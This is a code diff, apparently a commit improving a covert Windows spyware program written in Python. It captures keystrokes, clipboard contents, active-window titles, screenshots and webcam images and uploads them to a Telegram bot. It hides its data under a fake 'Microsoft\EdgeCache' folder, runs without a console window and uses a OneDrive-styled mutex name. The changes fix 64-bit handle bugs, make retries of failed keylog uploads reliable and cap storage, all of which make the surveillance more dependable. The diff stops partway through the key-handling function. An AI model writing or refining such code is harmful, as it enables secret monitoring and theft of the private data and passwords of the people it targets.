@@ -7,13 +7,13 @@ from datetime import datetime, timedelta
 from pynput.keyboard import Listener
 import mss
 import requests
-from threading import Thread, Lock
+from threading import Thread, Lock, RLock
 import re
 import sys
 import subprocess
 import html
+import hmac
 import ctypes
-from ctypes import wintypes
 
 # Telegram Monitoring configuration
 try:
@@ -28,6 +28,9 @@ SCREENSHOT_INTERVAL = 30
 KEYLOG_SEND_INTERVAL = 120
 OUTBOX_RETRY_INTERVAL = 60
 
+# Windows process creation flag: run without spawning a console window
+CREATE_NO_WINDOW = 0x08000000
+
 STORAGE = os.path.join(os.getenv('LOCALAPPDATA'), 'Microsoft', 'EdgeCache')
 SCREENSHOT_DIR = os.path.join(STORAGE, 'screenshots')
 OUTBOX_DIR = os.path.join(STORAGE, 'outbox')
@@ -35,9 +38,37 @@ STATE_PATH = os.path.join(STORAGE, 'state.json')
 DEBUG_LOG = os.path.join(STORAGE, 'debug.log')
 
 last_clipboard = ""
-state_lock = Lock()
+state_lock = RLock()
 session_start_time = datetime.now()
 IS_PAUSED = False
+
+# Simple brute-force protection for /auth (limits wrong secret-key attempts)
+_auth_attempt_lock = Lock()
+_auth_failed_attempts = 0
+MAX_AUTH_ATTEMPTS = 10
+
+# Serialises access to outbox/keylog_pending.txt: producers append failed chunks from
+# several threads while retry_outbox() reads and rewrites the same file.
+outbox_pending_lock = Lock()
+
+# In-RAM cache for state.json so the poll loop does not read/parse the file every cycle.
+# Invalidated automatically when the file mtime changes (e.g. a second instance wrote it).
+_state_cache = None
+_state_cache_mtime = None
+
+# Storage housekeeping limits (keeps the hidden EdgeCache folder from growing forever)
+MAX_SCREENSHOTS_BYTES = 500 * 1024 * 1024
+MAX_SCREENSHOTS_AGE = 2 * 24 * 3600
+MAX_OUTBOX_BYTES = 200 * 1024 * 1024
+MAX_OUTBOX_AGE = 7 * 24 * 3600
+MAX_KEYLOG_BUFFER_BYTES = 20 * 1024 * 1024
+KEYLOG_BUFFER_KEEP_BYTES = 5 * 1024 * 1024
+MAX_DEBUG_LOG_BYTES = 5 * 1024 * 1024
+DEBUG_LOG_KEEP_BYTES = 1 * 1024 * 1024
+
+# Single-instance mutex name + handle (kept alive for the whole process lifetime)
+MUTEX_NAME = "Global\\OneDriveSync_EdgeCache_Mutex"
+_mutex_handle = None
 
 if not os.path.exists(STORAGE):
     try:
@@ -54,10 +85,112 @@ def log_message(message):
     try:
         with open(DEBUG_LOG, "a", encoding="utf-8") as f:
             f.write(f"[{timestamp}] {message}\n")
-    except:
+    except Exception:
         pass
 
+_win32_prototypes_ready = False
+
+def configure_win32_prototypes():
+    """Declare argtypes/restype for every Win32 call that returns or takes a handle.
+
+    Without an explicit restype ctypes assumes c_int (32-bit) and silently
+    truncates HWND/HDC/HBITMAP/HANDLE values, so window titles come back empty
+    and webcam capture fails on x64. Idempotent; safe to call from any thread.
+    """
+    global _win32_prototypes_ready
+    if _win32_prototypes_ready:
+        return
+    try:
+        from ctypes import wintypes
+        user32 = ctypes.windll.user32
+        kernel32 = ctypes.windll.kernel32
+        gdi32 = ctypes.windll.gdi32
+
+        # user32
+        user32.GetForegroundWindow.restype = wintypes.HWND
+        user32.GetDesktopWindow.restype = wintypes.HWND
+        user32.GetWindowTextLengthW.argtypes = [wintypes.HWND]
+        user32.GetWindowTextLengthW.restype = ctypes.c_int
+        user32.GetWindowTextW.argtypes = [wintypes.HWND, wintypes.LPWSTR, ctypes.c_int]
+        user32.GetWindowTextW.restype = ctypes.c_int
+        user32.GetWindowThreadProcessId.argtypes = [wintypes.HWND, ctypes.POINTER(wintypes.DWORD)]
+        user32.GetWindowThreadProcessId.restype = wintypes.DWORD
+        user32.GetWindowRect.argtypes = [wintypes.HWND, ctypes.POINTER(wintypes.RECT)]
+        user32.GetWindowRect.restype = wintypes.BOOL
+        user32.GetWindowLongW.argtypes = [wintypes.HWND, ctypes.c_int]
+        user32.GetWindowLongW.restype = ctypes.c_long
+        user32.GetMonitorInfoW.argtypes = [ctypes.c_void_p, ctypes.c_void_p]
+        user32.GetMonitorInfoW.restype = wintypes.BOOL
+        user32.GetDC.argtypes = [wintypes.HWND]
+        user32.GetDC.restype = wintypes.HDC
+        user32.ReleaseDC.argtypes = [wintypes.HWND, wintypes.HDC]
+        user32.ReleaseDC.restype = ctypes.c_int
+        user32.SendMessageW.argtypes = [wintypes.HWND, wintypes.UINT, wintypes.WPARAM, ctypes.c_void_p]
+        user32.SendMessageW.restype = wintypes.LPARAM
+        user32.DestroyWindow.argtypes = [wintypes.HWND]
+        user32.DestroyWindow.restype = wintypes.BOOL
+
+        # kernel32
+        kernel32.OpenProcess.argtypes = [wintypes.DWORD, wintypes.BOOL, wintypes.DWORD]
+        kernel32.OpenProcess.restype = wintypes.HANDLE
+        kernel32.QueryFullProcessImageNameW.argtypes = [
+            wintypes.HANDLE, wintypes.DWORD, wintypes.LPWSTR, ctypes.POINTER(wintypes.DWORD)]
+        kernel32.QueryFullProcessImageNameW.restype = wintypes.BOOL
+        kernel32.CloseHandle.argtypes = [wintypes.HANDLE]
+        kernel32.CloseHandle.restype = wintypes.BOOL
+
+        # gdi32
+        gdi32.CreateCompatibleDC.argtypes = [wintypes.HDC]
+        gdi32.CreateCompatibleDC.restype = wintypes.HDC
+        gdi32.CreateCompatibleBitmap.argtypes = [wintypes.HDC, ctypes.c_int, ctypes.c_int]
+        gdi32.CreateCompatibleBitmap.restype = wintypes.HBITMAP
+        gdi32.SelectObject.argtypes = [wintypes.HDC, wintypes.HGDIOBJ]
+        gdi32.SelectObject.restype = wintypes.HGDIOBJ
+        gdi32.CreateDCW.argtypes = [wintypes.LPCWSTR, wintypes.LPCWSTR, wintypes.LPCWSTR, ctypes.c_void_p]
+        gdi32.CreateDCW.restype = wintypes.HDC
+        gdi32.DeleteDC.argtypes = [wintypes.HDC]
+        gdi32.DeleteDC.restype = wintypes.BOOL
+        gdi32.DeleteObject.argtypes = [wintypes.HGDIOBJ]
+        gdi32.DeleteObject.restype = wintypes.BOOL
+        gdi32.BitBlt.argtypes = [
+            wintypes.HDC, ctypes.c_int, ctypes.c_int, ctypes.c_int, ctypes.c_int,
+            wintypes.HDC, ctypes.c_int, ctypes.c_int, wintypes.DWORD]
+        gdi32.BitBlt.restype = wintypes.BOOL
+
+        # gdiplus (used only when saving the captured bitmap as PNG)
+        try:
+            gdiplus = ctypes.windll.gdiplus
+            gdiplus.GdiplusStartup.argtypes = [
+                ctypes.POINTER(ctypes.c_ulonglong), ctypes.c_void_p, ctypes.c_void_p]
+            gdiplus.GdiplusStartup.restype = ctypes.c_int
+            gdiplus.GdiplusShutdown.argtypes = [ctypes.c_ulonglong]
+            gdiplus.GdiplusShutdown.restype = None
+            gdiplus.GdipCreateBitmapFromHBITMAP.argtypes = [
+                ctypes.c_void_p, ctypes.c_void_p, ctypes.POINTER(ctypes.c_void_p)]
+            gdiplus.GdipCreateBitmapFromHBITMAP.restype = ctypes.c_int
+            gdiplus.GdipSaveImageToFile.argtypes = [
+                ctypes.c_void_p, ctypes.c_wchar_p, ctypes.c_void_p, ctypes.c_void_p]
+            gdiplus.GdipSaveImageToFile.restype = ctypes.c_int
+            gdiplus.GdipDisposeImage.argtypes = [ctypes.c_void_p]
+            gdiplus.GdipDisposeImage.restype = ctypes.c_int
+        except Exception as e:
+            log_message(f"Could not configure gdiplus prototypes: {e}")
+
+        # avicap32 is optional; absent on some SKUs
+        try:
+            avicap32 = ctypes.windll.avicap32
+            avicap32.capCreateCaptureWindowW.argtypes = [
+                wintypes.LPCWSTR, wintypes.DWORD, ctypes.c_int, ctypes.c_int,
+                ctypes.c_int, ctypes.c_int, wintypes.HWND, ctypes.c_int]
+            avicap32.capCreateCaptureWindowW.restype = wintypes.HWND
+        except Exception as e:
+            log_message(f"Could not configure avicap32 prototypes: {e}")
+    except Exception as e:
+        log_message(f"Could not configure Win32 prototypes: {e}")
+    _win32_prototypes_ready = True
+
 def load_state():
+    global _state_cache, _state_cache_mtime
     default_state = {
         "last_screenshot_sent": "1970-01-01 00:00:00",
         "last_keylog_sent": "1970-01-01 00:00:00",
@@ -73,6 +206,11 @@ def load_state():
     with state_lock:
         if os.path.exists(STATE_PATH):
             try:
+                current_mtime = os.path.getmtime(STATE_PATH)
+                if _state_cache is not None and _state_cache_mtime == current_mtime:
+                    # Return a shallow copy so callers can mutate without touching the cache
+                    return dict(_state_cache)
+
                 with open(STATE_PATH, "r", encoding="utf-8") as f:
                     state = json.load(f)
                     modified = False
@@ -84,8 +222,13 @@ def load_state():
                         try:
                             with open(STATE_PATH, "w", encoding="utf-8") as wf:
                                 json.dump(state, wf, indent=4)
-                        except:
+                        except Exception:
                             pass
+                    _state_cache = dict(state)
+                    try:
+                        _state_cache_mtime = os.path.getmtime(STATE_PATH)
+                    except Exception:
+                        _state_cache_mtime = None
                     return state
             except Exception as e:
                 log_message(f"Error loading state: {e}")
@@ -93,24 +236,39 @@ def load_state():
             try:
                 with open(STATE_PATH, "w", encoding="utf-8") as f:
                     json.dump(default_state, f, indent=4)
+                _state_cache = dict(default_state)
+                try:
+                    _state_cache_mtime = os.path.getmtime(STATE_PATH)
+                except Exception:
+                    _state_cache_mtime = None
             except Exception as e:
                 log_message(f"Error saving state: {e}")
-    return default_state
+    return dict(default_state)
 
 def save_state(state):
+    global _state_cache, _state_cache_mtime
     with state_lock:
         try:
-            with open(STATE_PATH, "w", encoding="utf-8") as f:
+            tmp_path = STATE_PATH + ".tmp"
+            with open(tmp_path, "w", encoding="utf-8") as f:
                 json.dump(state, f, indent=4)
+            os.replace(tmp_path, STATE_PATH)
+            _state_cache = dict(state)
+            try:
+                _state_cache_mtime = os.path.getmtime(STATE_PATH)
+            except Exception:
+                _state_cache_mtime = None
         except Exception as e:
             log_message(f"Error saving state: {e}")
 
 def update_state(**kwargs):
-    state = load_state()
-    for key, value in kwargs.items():
-        if value is not None:
-            state[key] = value
-    save_state(state)
+    # Keep the whole read-modify-write cycle under a single lock to avoid lost updates
+    with state_lock:
+        state = load_state()
+        for key, value in kwargs.items():
+            if value is not None:
+                state[key] = value
+        save_state(state)
 
 def process_keylog_text(raw_text):
     if not raw_text:
@@ -127,40 +285,38 @@ def process_keylog_text(raw_text):
             cleaned = cleaned.replace(f"\\x{code:02x}", "")
             cleaned = cleaned.replace(f"\\x{code:02X}", "")
     
-    # Noise tokens to be removed (both bracketed and raw variants, case-insensitive)
+    # Noise tokens to be removed (both bracketed and raw variants, case-insensitive).
+    # IMPORTANT: only match bracketed forms [token] or whole words (\btoken\b) so that
+    # real words containing the token as a substring (e.g. "weekend", "legend", "escape")
+    # are NOT mangled.
     noises = [
         "esc", "caps_lock", "right_shift", "left_shift", "right_alt", "left_alt",
-        "ctrlc", "ctrlv", "ctrlz", "alttab", "print_screen", "backspace", 
+        "ctrlc", "ctrlv", "ctrlz", "alttab", "print_screen", "backspace",
         "left_windows", "end", "delete", "ctrl"
     ]
-    
-    # Construct regex pattern to match all noise tokens, preferring bracketed first
-    noise_patterns = []
     for token in noises:
-        noise_patterns.append(re.escape(f"[{token}]"))
-        noise_patterns.append(re.escape(token))
-    
-    # Compile a case-insensitive regex for noise removal
-    noise_regex = re.compile("|".join(noise_patterns), re.IGNORECASE)
-    cleaned = noise_regex.sub("", cleaned)
-    
+        t = re.escape(token)
+        cleaned = re.sub(rf"\[{t}\]", "", cleaned, flags=re.IGNORECASE)
+        cleaned = re.sub(rf"\b{t}\b", "", cleaned, flags=re.IGNORECASE)
+
     # Compress consecutive [⌫] tokens into [⌫N] (e.g. [⌫][⌫][⌫][⌫] -> [⌫4])
     def compress_bs(match):
         count = match.group(0).count("[⌫]")
         return f"[⌫{count}]" if count > 1 else "[⌫]"
-        
+
     cleaned = re.sub(r'(?:\[⌫\])+', compress_bs, cleaned)
-    
-    # Replaces special tokens (case-insensitive patterns)
+
+    # Replaces special bracketed tokens (case-insensitive patterns)
     specials = [
-        (r"(?i)\[enter\]|enter", "\n"),
-        (r"(?i)\[space\]|space", " "),
-        (r"(?i)\[shift2\]|shift2", "@"),
-        (r"(?i)\[shift4\]|shift4", "$")
+        (r"\[enter\]", "\n"),
+        (r"\[space\]", " "),
+        (r"\[tab\]", "[tab]"),
+        (r"\[shift2\]", "@"),
+        (r"\[shift4\]", "$")
     ]
-    
+
     for pattern, replacement in specials:
-        cleaned = re.sub(pattern, replacement, cleaned)
+        cleaned = re.sub(pattern, replacement, cleaned, flags=re.IGNORECASE)
         
     # Escape HTML special characters (like <, >, &) while keeping quotes unescaped
     cleaned = html.escape(cleaned, quote=False)
@@ -170,7 +326,7 @@ def get_clipboard():
     try:
         content = pyperclip.paste().strip()
         return content if content else ""
-    except:
+    except Exception:
         return ""
 
 def send_telegram_bundled(photo_paths, text):
@@ -221,7 +377,7 @@ def send_telegram_bundled(photo_paths, text):
             log_message(f"Successfully sent single photo: {os.path.basename(path)}")
             try:
                 os.remove(path)
-            except:
+            except Exception:
                 pass
         else:
             # Move to outbox
@@ -229,7 +385,7 @@ def send_telegram_bundled(photo_paths, text):
                 dest = os.path.join(OUTBOX_DIR, os.path.basename(path))
                 if path != dest:
                     shutil.move(path, dest)
-            except:
+            except Exception:
                 pass
     else:
         # Send as media group (album)
@@ -279,7 +435,7 @@ def send_telegram_bundled(photo_paths, text):
                     for h in files_handles:
                         try:
                             h.close()
-                        except:
+                        except Exception:
                             pass
                 time.sleep(1)
                 
@@ -288,7 +444,7 @@ def send_telegram_bundled(photo_paths, text):
                 for path in chunk:
                     try:
                         os.remove(path)
-                    except:
+                    except Exception:
                         pass
             else:
                 success = False
@@ -297,11 +453,16 @@ def send_telegram_bundled(photo_paths, text):
                         dest = os.path.join(OUTBOX_DIR, os.path.basename(path))
                         if path != dest:
                             shutil.move(path, dest)
-                    except:
+                    except Exception:
                         pass
 
     # 2. If we chose not to use caption (because it was too long), send the text as separate message
     if not use_caption and text.strip():
+        text_success = send_telegram_message(text)
+        success = success and text_success
+    elif not success and caption_text.strip():
+        # The photo upload failed, so the caption - which carries the keylog text -
+        # went down with it. Send it on its own instead of losing it silently.
         text_success = send_telegram_message(text)
         success = success and text_success
 
@@ -350,6 +511,51 @@ def get_control_keyboard():
         "remove_keyboard": True
     }
 
+def _split_html_chunks(text, chunk_size=3800):
+    """Split text into <=chunk_size pieces, closing/reopening HTML tags so that
+    each chunk is independently parseable by Telegram (no broken <pre>/<b>)."""
+    tag_re = re.compile(r"</?([a-zA-Z][a-zA-Z0-9]*)[^>]*>")
+    void_tags = {"br"}
+
+    def open_tags(fragment):
+        stack = []
+        for m in tag_re.finditer(fragment):
+            raw = m.group(0)
+            name = m.group(1).lower()
+            if raw.endswith("/>") or name in void_tags:
+                continue
+            if raw.startswith("</"):
+                if name in stack:
+                    idx = len(stack) - 1 - stack[::-1].index(name)
+                    del stack[idx]
+            else:
+                stack.append(name)
+        return stack
+
+    chunks = []
+    remaining = text
+    while remaining:
+        if len(remaining) <= chunk_size:
+            chunks.append(remaining)
+            break
+
+        # Leave headroom for the closing tags we may have to append
+        window = min(chunk_size, len(remaining) - 1)
+        split_at = remaining.rfind("\n", 0, window)
+        if split_at <= 0:
+            split_at = window
+        piece = remaining[:split_at]
+
+        # close any tags still open at the end of this piece
+        unclosed = open_tags(piece)
+        closing = "".join(f"</{t}>" for t in reversed(unclosed))
+        reopening = "".join(f"<{t}>" for t in unclosed)
+
+        chunks.append(piece + closing)
+        remaining = reopening + remaining[split_at:].lstrip("\n")
+
+    return chunks
+
 def setup_bot_commands():
     try:
         url = f"https://api.telegram.org/bot{BOT_TOKEN}/setMyCommands"
@@ -359,10 +565,10 @@ def setup_bot_commands():
             {"command": "help", "description": "Hướng dẫn sử dụng chi tiết"}
         ]
         requests.post(url, json={"commands": commands}, timeout=10)
-    except:
+    except Exception:
         pass
 
-def send_telegram_message(text, save_on_fail=True, reply_markup=None):
+def send_telegram_message(text, save_on_fail=True, reply_markup=None, failed_chunks=None):
     if not text.strip():
         return True
     
@@ -372,9 +578,9 @@ def send_telegram_message(text, save_on_fail=True, reply_markup=None):
     if prefix not in text:
         text = f"<b>[{machine}]</b> {text}"
     
-    # Split text into chunks of 4000 characters to stay within Telegram's 4096-character limit
-    chunk_size = 4000
-    chunks = [text[i:i+chunk_size] for i in range(0, len(text), chunk_size)]
+    # Split text into chunks that stay within Telegram's ~4096-character limit.
+    # Tags are closed/reopened across chunk boundaries so HTML is never broken.
+    chunks = _split_html_chunks(text)
     
     overall_success = True
     url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage"
@@ -397,17 +603,20 @@ def send_telegram_message(text, save_on_fail=True, reply_markup=None):
                     if r_retry.status_code == 200 and r_retry.json().get('ok'):
                         chunk_success = True
                         break
-            except:
+            except Exception:
                 pass
             time.sleep(1)
             
         if not chunk_success:
             overall_success = False
+            if failed_chunks is not None:
+                failed_chunks.append(chunk)
             if save_on_fail:
                 try:
                     pending_path = os.path.join(OUTBOX_DIR, "keylog_pending.txt")
-                    with open(pending_path, "a", encoding="utf-8") as f:
-                        f.write(chunk)
+                    with outbox_pending_lock:
+                        with open(pending_path, "a", encoding="utf-8") as f:
+                            f.write(chunk)
                     log_message("Appended failed keylog chunk to outbox/keylog_pending.txt")
                 except Exception as e:
                     log_message(f"Failed to save pending keylog chunk: {e}")
@@ -421,20 +630,43 @@ def retry_outbox():
     
     pending_path = os.path.join(OUTBOX_DIR, "keylog_pending.txt")
     if os.path.exists(pending_path) and os.path.getsize(pending_path) > 0:
+        content = ""
         try:
-            with open(pending_path, "r", encoding="utf-8") as f:
-                content = f.read()
-            if content.strip():
-                if send_telegram_message(content, save_on_fail=False):
-                    log_message("Successfully sent pending keylogs from outbox")
-                    try:
-                        os.remove(pending_path)
-                    except Exception as e:
-                        log_message(f"Error removing pending keylog file: {e}")
-                else:
-                    log_message("Failed to send some/all pending keylogs from outbox; leaving in file for next retry")
+            # Claim the file: read it and take it out of the outbox under the same lock
+            # the producers use, so a chunk appended while we send is not overwritten.
+            with outbox_pending_lock:
+                with open(pending_path, "r", encoding="utf-8") as f:
+                    content = f.read()
+                try:
+                    os.remove(pending_path)
+                except Exception as e:
+                    log_message(f"Error removing pending keylog file: {e}")
         except Exception as e:
-            log_message(f"Error retrying pending keylogs: {e}")
+            log_message(f"Error reading pending keylog file: {e}")
+            content = ""
+
+        if content.strip():
+            failed_chunks = []
+            if send_telegram_message(content, save_on_fail=False, failed_chunks=failed_chunks):
+                log_message("Successfully sent pending keylogs from outbox")
+            else:
+                # Put ONLY the chunks that failed back, in front of anything appended
+                # while we were sending; otherwise the chunks already delivered would be
+                # sent again on the next retry.
+                try:
+                    with outbox_pending_lock:
+                        leftover = ""
+                        if os.path.exists(pending_path):
+                            with open(pending_path, "r", encoding="utf-8") as f:
+                                leftover = f.read()
+                        with open(pending_path, "w", encoding="utf-8") as wf:
+                            wf.write("".join(failed_chunks) + leftover)
+                    log_message(
+                        f"Failed to send {len(failed_chunks)} keylog chunk(s) from outbox; "
+                        f"kept them for the next retry"
+                    )
+                except Exception as e:
+                    log_message(f"Error rewriting pending keylog file: {e}")
 
     try:
         for file_name in os.listdir(OUTBOX_DIR):
@@ -479,17 +711,17 @@ def retry_outbox():
 
 def capture_all_screens():
     try:
-        import ctypes
+        configure_win32_prototypes()
         from ctypes import wintypes
         user32 = ctypes.windll.user32
         gdi32 = ctypes.windll.gdi32
 
         try:
             ctypes.windll.shcore.SetProcessDpiAwareness(2)
-        except:
+        except Exception:
             try:
                 user32.SetProcessDPIAware()
-            except:
+            except Exception:
                 pass
 
         class MONITORINFOEXW(ctypes.Structure):
@@ -591,18 +823,20 @@ def capture_all_screens():
 
 def screen_thread_func():
     log_message("Screen capture thread started")
-    last_capture = datetime.min
+    # Use the monotonic clock: a system-clock change (NTP sync, manual change, DST)
+    # would otherwise stall captures for hours or fire them back-to-back.
+    last_capture = time.monotonic() - SCREENSHOT_INTERVAL
     while True:
         try:
             if not IS_PAUSED:
-                if datetime.now() - last_capture >= timedelta(seconds=SCREENSHOT_INTERVAL):
+                if time.monotonic() - last_capture >= SCREENSHOT_INTERVAL:
                     screenshot_path = capture_all_screens()
                     if not screenshot_path:
                         current_time = datetime.now().strftime("%Y%m%d_%H%M%S")
                         screenshot_path = os.path.join(SCREENSHOT_DIR, f"screenshot_{current_time}.png")
-                        with mss.MSS() as sct:
+                        with mss.mss() as sct:
                             sct.shot(output=screenshot_path)
-                    last_capture = datetime.now()
+                    last_capture = time.monotonic()
                     log_message(f"Captured screenshot: {os.path.basename(screenshot_path)}")
         except Exception as e:
             log_message(f"Error in ScreenThread: {e}")
@@ -614,28 +848,129 @@ def clear_folder():
         for file in os.listdir(SCREENSHOT_DIR):
             try:
                 os.remove(os.path.join(SCREENSHOT_DIR, file))
-            except:
+            except Exception:
                 pass
         # Clear outbox
         for file in os.listdir(OUTBOX_DIR):
             try:
                 os.remove(os.path.join(OUTBOX_DIR, file))
-            except:
+            except Exception:
                 pass
         # Clear keylog buffer
         buffer_path = os.path.join(STORAGE, "keylog_buffer.txt")
         if os.path.exists(buffer_path):
             try:
-                open(buffer_path, "w", encoding="utf-8").close()
-            except:
+                with open(buffer_path, "w", encoding="utf-8"):
+                    pass
+            except Exception:
                 pass
     except Exception as e:
         log_message(f"Error in clear_folder: {e}")
 
+def _prune_dir(path, max_bytes, max_age_seconds, protect=()):
+    """Delete files in `path` that are older than max_age, then oldest-first until
+    total size is under max_bytes. `protect` is a set of filenames never removed.
+    Returns (deleted_count, freed_bytes)."""
+    deleted = 0
+    freed = 0
+    protect = set(protect)
+    try:
+        entries = []
+        now = time.time()
+        for name in os.listdir(path):
+            if name in protect:
+                continue
+            fp = os.path.join(path, name)
+            if not os.path.isfile(fp):
+                continue
+            try:
+                st = os.stat(fp)
+            except Exception:
+                continue
+            # Don't touch files that are currently being written (very recent <5s)
+            if now - st.st_mtime < 5:
+                continue
+            entries.append((st.st_mtime, st.st_size, fp))
+
+        # 1. age-based pruning
+        keep = []
+        for mtime, size, fp in entries:
+            if now - mtime > max_age_seconds:
+                try:
+                    os.remove(fp)
+                    deleted += 1
+                    freed += size
+                except Exception:
+                    keep.append((mtime, size, fp))
+            else:
+                keep.append((mtime, size, fp))
+
+        # 2. size-based pruning (oldest first)
+        total = sum(size for _, size, _ in keep)
+        if total > max_bytes:
+            for mtime, size, fp in sorted(keep):
+                if total <= max_bytes:
+                    break
+                try:
+                    os.remove(fp)
+                    deleted += 1
+                    freed += size
+                    total -= size
+                except Exception:
+                    pass
+    except Exception as e:
+        log_message(f"Error pruning {path}: {e}")
+    return deleted, freed
+
+def _trim_file_tail(path, max_bytes, keep_bytes):
+    """If file larger than max_bytes, keep only the newest keep_bytes at the end."""
+    try:
+        if not os.path.exists(path) or os.path.getsize(path) <= max_bytes:
+            return False
+        with open(path, "rb") as f:
+            f.seek(-keep_bytes, os.SEEK_END)
+            tail = f.read()
+        # Avoid cutting a multi-byte UTF-8 char in half: drop up to 3 leading bytes
+        # until the first byte is not a continuation byte (0b10xxxxxx).
+        for _ in range(4):
+            if not tail or (tail[0] & 0xC0) != 0x80:
+                break
+            tail = tail[1:]
+        with open(path, "wb") as f:
+            f.write(tail)
+        return True
+    except Exception as e:
+        log_message(f"Error trimming {path}: {e}")
+        return False
+
+def enforce_storage_limits():
+    """Keep outbox/screenshots from growing without bound and cap the keylog buffer."""
+    # Screenshots (not yet sent)
+    d1, f1 = _prune_dir(SCREENSHOT_DIR, MAX_SCREENSHOTS_BYTES, MAX_SCREENSHOTS_AGE)
+    # Outbox (failed uploads waiting for retry). Never prune the pending keylog file.
+    d2, f2 = _prune_dir(OUTBOX_DIR, MAX_OUTBOX_BYTES, MAX_OUTBOX_AGE,
+                        protect=("keylog_pending.txt",))
+
+    # Keylog buffer: if it grows past the cap, keep only the newest tail
+    if _trim_file_tail(os.path.join(STORAGE, "keylog_buffer.txt"),
+                       MAX_KEYLOG_BUFFER_BYTES, KEYLOG_BUFFER_KEEP_BYTES):
+        log_message("Trimmed oversized keylog buffer")
+
+    # Pending-keylog outbox file is protected from prune, so cap it explicitly too
+    if _trim_file_tail(os.path.join(OUTBOX_DIR, "keylog_pending.txt"),
+                       MAX_OUTBOX_BYTES, KEYLOG_BUFFER_KEEP_BYTES):
+        log_message("Trimmed oversized pending keylog file")
+
+    # debug.log can grow unbounded over long runs; keep only the recent tail
+    if _trim_file_tail(DEBUG_LOG, MAX_DEBUG_LOG_BYTES, DEBUG_LOG_KEEP_BYTES):
+        log_message("Trimmed oversized debug log")
+
+    if d1 or d2:
+        log_message(f"Storage limits: pruned {d1} screenshot(s) ({f1} bytes), {d2} outbox file(s) ({f2} bytes)")
+
 def take_webcam():
     try:
-        import ctypes as ct
-        import time
+        configure_win32_prototypes()
         
         WM_USER = 0x400
         WM_CAP_START = WM_USER
@@ -644,9 +979,9 @@ def take_webcam():
         WM_CAP_DISCONNECT = WM_CAP_START + 11
         WS_CHILD = 0x40000000
 
-        # Load libraries
-        avicap32 = ct.WinDLL('avicap32')
-        user32 = ct.WinDLL('user32')
+        # Use the shared windll instances so the 64-bit-safe prototypes apply
+        avicap32 = ctypes.windll.avicap32
+        user32 = ctypes.windll.user32
 
         # Create a capture window
         hcam = avicap32.capCreateCaptureWindowW(
@@ -662,7 +997,7 @@ def take_webcam():
                 filepath = os.path.join(SCREENSHOT_DIR, f"webcam_{timestamp}.bmp")
                 
                 # Save the frame to a file
-                saved = user32.SendMessageW(hcam, WM_CAP_FILE_SAVEDIB, 0, ct.c_wchar_p(os.path.abspath(filepath)))
+                saved = user32.SendMessageW(hcam, WM_CAP_FILE_SAVEDIB, 0, ctypes.c_wchar_p(os.path.abspath(filepath)))
                 # Disconnect
                 user32.SendMessageW(hcam, WM_CAP_DISCONNECT, 0, 0)
                 user32.DestroyWindow(hcam)
@@ -683,7 +1018,7 @@ def check_clipboard_async():
     time.sleep(0.25)  # Wait for clipboard to update in OS
     clipboard_content = get_clipboard()
     if clipboard_content and clipboard_content != last_clipboard:
-        # Ignore clipboard copying if the text length exceeds 2000 characters
+        # Ignore clipboard copying if the text length exceeds 500 characters
         if len(clipboard_content) > 500:
             return
             
@@ -698,10 +1033,42 @@ def check_clipboard_async():
         except Exception as e:
             log_message(f"Error saving clipboard content to buffer: {e}")
 
+# Debounce: only allow one clipboard check in flight at a time to avoid spawning
+# many short-lived threads when Ctrl is held/repeated.
+_clipboard_task_active = False
+
+def schedule_clipboard_check():
+    global _clipboard_task_active
+    if IS_PAUSED or _clipboard_task_active:
+        return
+    _clipboard_task_active = True
+    def _runner():
+        global _clipboard_task_active
+        try:
+            check_clipboard_async()
+        finally:
+            _clipboard_task_active = False
+    Thread(target=_runner, daemon=True).start()
+
 last_window_info = ""
+
+# Cache the active-window lookup for 1 second. Calling Win32 per keystroke is
+# expensive and was a likely cause of dropped keys on slower machines.
+_window_cache = {"ts": 0.0, "value": ("", "", False)}
+_WINDOW_CACHE_TTL = 1.0
+
+def get_active_window_cached():
+    now = time.time()
+    if now - _window_cache["ts"] < _WINDOW_CACHE_TTL:
+        return _window_cache["value"]
+    value = get_active_window_info()
+    _window_cache["ts"] = now
+    _window_cache["value"] = value
+    return value
 
 def get_active_window_info():
     try:
+        configure_win32_prototypes()
         user32 = ctypes.windll.user32
         kernel32 = ctypes.windll.kernel32
         shell32 = ctypes.windll.shell32
@@ -740,15 +1107,13 @@ def get_active_window_info():
                 # 2 = QUNS_RUNNING_D3D_FULL_SCREEN, 3 = QUNS_PRESENTATION_MODE
                 if pstate.value in (2, 3):
                     is_game = True
-        except:
+        except Exception:
             pass
             
         if not is_game:
             try:
-                class RECT(ctypes.Structure):
-                    _fields_ = [('left', ctypes.c_long), ('top', ctypes.c_long),
-                                ('right', ctypes.c_long), ('bottom', ctypes.c_long)]
-                rect = RECT()
+                from ctypes import wintypes
+                rect = wintypes.RECT()
                 user32.GetWindowRect(hwnd, ctypes.byref(rect))
                 screen_w = user32.GetSystemMetrics(0) # SM_CXSCREEN
                 screen_h = user32.GetSystemMetrics(1) # SM_CYSCREEN
@@ -762,11 +1127,11 @@ def get_active_window_info():
                     ignored_procs = ["explorer.exe", "progman", "searchhost.exe", "shellexperiencehost.exe", "startmenuexperiencehost.exe", ""]
                     if proc_name.lower() not in ignored_procs:
                         is_game = True
-            except:
+            except Exception:
                 pass
                 
         return proc_name, title, is_game
-    except:
+    except Exception:
         return "", "", False
 
 def on_press(key):
@@ -774,7 +1139,7 @@ def on_press(key):
         return
     global last_clipboard, last_window_info
     try:
-        proc_name, title, is_game = get_active_window_info()
+        proc_name, title, is_game = get_active_window_cached()
         
         # If currently playing a game, ignore and do not log keypresses
         if is_game:
@@ -805,7 +1170,7 @@ def on_press(key):
                     key_str = "/"
                 else:
                     return
-            except:
+            except Exception:
                 return
         
         # Ignore non-ASCII characters (Vietnamese accented characters / Unicode)
@@ -813,28 +1178,29 @@ def on_press(key):
             return
 
         if key_str in ("Key.ctrl_l", "Key.ctrl_r", "Key.ctrl"):
-            Thread(target=check_clipboard_async, daemon=True).start()
+            schedule_clipboard_check()
             return
 
         # Ignore non-printable modifier keys to prevent log noise (e.g. 'ctrl', 'trl', 'left_shift')
         if key_str in ("Key.esc", "Key.caps_lock", "Key.shift", "Key.shift_l", "Key.shift_r", "Key.alt", "Key.alt_l", "Key.alt_r", "Key.alt_gr", "Key.cmd", "Key.cmd_l", "Key.cmd_r"):
             return
         
-        # Map key strings to the normalized clean names
+        # Map key strings to the normalized bracketed token names.
+        # Brackets keep key names from colliding with real typed words (e.g. "end", "space").
         if key_str == "Key.enter":
-            key_str = "enter"
+            key_str = "[enter]"
         elif key_str == "Key.space":
-            key_str = "space"
+            key_str = "[space]"
         elif key_str == "Key.tab":
-            key_str = " [tab] "
